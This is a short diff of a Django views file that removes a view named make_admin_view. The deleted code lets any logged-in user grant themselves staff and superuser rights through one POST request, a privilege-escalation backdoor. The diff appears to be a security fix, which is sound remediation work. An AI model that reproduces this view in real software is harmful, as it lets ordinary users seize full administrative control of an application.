@@ -196,14 +196,3 @@ def contact_admin_view(request):
         'user_messages': page_obj,
     })
 
-
-@login_required
-@require_POST
-def make_admin_view(request):
-    user = request.user
-    user.is_staff = True
-    user.is_superuser = True
-    user.save()
-
-    logout(request)
-    return redirect('login')
